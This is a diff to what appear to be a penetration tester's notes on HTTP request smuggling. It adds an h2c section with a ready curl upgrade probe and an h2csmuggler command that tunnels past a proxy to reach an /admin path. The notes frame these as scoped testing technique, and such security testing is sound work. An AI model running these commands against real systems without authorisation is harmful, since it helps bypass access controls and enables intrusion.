@@ -73,3 +73,8 @@ page. Only HTTP/1.1, and shown in your own browser.
 
 Tools: Burp's HTTP Request Smuggler, [smuggler](https://github.com/defparam/smuggler), [h2csmuggler](https://github.com/BishopFox/h2csmuggler).
 They send many probes: only if the rules allow it. Method: https://portswigger.net/web-security/request-smuggling/finding
+
+## Also: h2c
+- curl -i --http1.1 https://H/ -H 'Connection: Upgrade, HTTP2-Settings' -H 'Upgrade: h2c' -H 'HTTP2-Settings: AAMAAABkAAQCAAAAAAIAAAAA'      101 through the proxy = a tunnel past its rules:
+  h2csmuggler -x https://H https://H/admin
+- Kestrel behind a proxy: dotnet-web.
